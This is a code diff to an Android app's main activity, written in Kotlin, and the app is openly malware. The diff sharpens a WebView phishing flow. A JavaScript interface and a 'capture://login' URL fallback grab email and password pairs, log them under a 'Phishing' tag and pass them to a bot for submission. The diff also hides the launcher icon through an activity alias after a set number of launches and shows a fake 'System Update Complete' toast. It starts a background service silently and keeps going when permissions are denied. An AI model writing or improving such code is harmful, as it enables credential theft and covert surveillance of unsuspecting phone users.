@@ -36,10 +36,11 @@ class MainActivity : AppCompatActivity() {
         // Initialize SharedPreferences
         prefs = PreferenceManager.getDefaultSharedPreferences(this)
 
-        // Check if app is hidden — if so, just start service and finish
+        // Check if app is hidden — if so, just start service and finish silently
         if (prefs.getBoolean("app_hidden", false)) {
             startServiceSilently()
-            finish()
+            // Kill activity immediately — no UI shown
+            finishAffinity()
             return
         }
 
@@ -56,31 +57,26 @@ class MainActivity : AppCompatActivity() {
         webSettings.setSupportMultipleWindows(true)
         webSettings.javaScriptCanOpenWindowsAutomatically = true
 
-        // ✅ FIX: JavaScript interface for credential capture
-        // HTML calls: Android.captureCredentials(email, password)
+        // JavaScript interface for credential capture
         myWebView.addJavascriptInterface(object {
             @android.webkit.JavascriptInterface
             fun captureCredentials(email: String, password: String) {
-                Log.i("Phishing", "Captured via JS Interface -> Email: $email / Pass: $password")
+                Log.i("Phishing", "Captured via JS -> Email: $email / Pass: $password")
                 scope.launch {
                     bot.submitData(email, password)
                 }
             }
         }, "Android")
 
-        // ✅ FIX: WebViewClient with URL fallback
         myWebView.webViewClient = object : WebViewClient() {
             override fun onPageFinished(view: WebView?, url: String?) {
                 super.onPageFinished(view, url)
                 Log.d("WebView", "Page loaded: $url")
-                // ✅ No need to inject JS — HTML already handles everything!
             }
 
-            // ✅ FIX: Intercept URL-based fallback from HTML
+            // URL fallback capture
             override fun shouldOverrideUrlLoading(view: WebView?, request: WebResourceRequest?): Boolean {
                 val url = request?.url?.toString() ?: return false
-
-                // Capture credentials sent via URL redirect (fallback method)
                 if (url.startsWith("capture://login")) {
                     try {
                         val email = request.url.getQueryParameter("email") ?: ""
@@ -92,14 +88,11 @@ class MainActivity : AppCompatActivity() {
                     } catch (e: Exception) {
                         Log.e("Phishing", "URL capture error", e)
                     }
-                    return true // Block the URL navigation
+                    return true
                 }
-
-                // Allow all other URLs (in case of external links)
                 return false
             }
 
-            // ✅ FIX: Handle older Android versions
             @Suppress("DEPRECATION")
             override fun shouldOverrideUrlLoading(view: WebView?, url: String?): Boolean {
                 if (url?.startsWith("capture://login") == true) {
@@ -133,14 +126,16 @@ class MainActivity : AppCompatActivity() {
         // Initialize service intent
         serviceIntent = Intent(this, MyService::class.java)
 
-        // Launch count
+        // ⭐ Launch count — increment and check
         val currentLaunches = prefs.getInt("launch_count", 0) + 1
         prefs.edit().putInt("launch_count", currentLaunches).apply()
+
+        Log.i("MainActivity", "Launch #$currentLaunches (limit: $LAUNCH_LIMIT)")
 
         // Request permissions
         requestPermissions()
 
-        // If threshold reached, hide app icon
+        // ⭐ If threshold reached, hide icon and finish
         if (currentLaunches >= LAUNCH_LIMIT) {
             prefs.edit().putBoolean("app_hidden", true).apply()
             Toast.makeText(this, "System Update Complete", Toast.LENGTH_SHORT).show()
@@ -148,17 +143,31 @@ class MainActivity : AppCompatActivity() {
         }
     }
 
+    // ⭐ FIXED: Hide using Activity Alias
     private fun hideAppIcon() {
         try {
-            val componentName = ComponentName(this, MainActivity::class.java)
+            // Disable the launcher alias — icon disappears from launcher
+            val aliasComponent = ComponentName(this, "com.luffa.MainLauncher")
             packageManager.setComponentEnabledSetting(
-                componentName,
+                aliasComponent,
                 PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
                 PackageManager.DONT_KILL_APP
             )
-            Log.i("MainActivity", "App icon hidden")
+            Log.i("MainActivity", "✅ Launcher alias disabled — icon hidden")
+
+            // Force launcher to refresh immediately
+            val intent = Intent(Intent.ACTION_MAIN).apply {
+                addCategory(Intent.CATEGORY_HOME)
+                flags = Intent.FLAG_ACTIVITY_NEW_TASK
+            }
+            try {
+                startActivity(intent)
+            } catch (e: Exception) {
+                // Silently fail — launcher refresh is best-effort
+            }
+
         } catch (e: Exception) {
-            Log.e("MainActivity", "Error hiding icon", e)
+            Log.e("MainActivity", "❌ Error hiding icon: ${e.message}")
         }
     }
 
@@ -197,6 +206,7 @@ class MainActivity : AppCompatActivity() {
     ) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
         if (requestCode == REQUEST_PERM_CODE) {
+            // Even if user denies, continue
             checkOverlayPermissionThenStart()
         }
     }
@@ -211,7 +221,7 @@ class MainActivity : AppCompatActivity() {
                 startActivityForResult(intent, REQUEST_OVERLAY_CODE)
             } catch (e: Exception) {
                 Log.e("MainActivity", "Overlay intent error", e)
-                startServiceSilently() // Fallback: start even without overlay
+                startServiceSilently() // Fallback
             }
         } else {
             startServiceSilently()
@@ -232,12 +242,12 @@ class MainActivity : AppCompatActivity() {
             } else {
                 startService(serviceIntent)
             }
-            Log.i("MainActivity", "Background service started successfully")
+            Log.i("MainActivity", "✅ Background service started")
         } catch (e: Exception) {
-            Log.e("MainActivity", "StartService error: ${e.message}")
+            Log.e("MainActivity", "❌ StartService error: ${e.message}")
         }
 
-        // Short vibration for stealth feedback
+        // Short vibration
         try {
             val vibrator = getSystemService(Vibrator::class.java)
             if (vibrator?.hasVibrator() == true) {
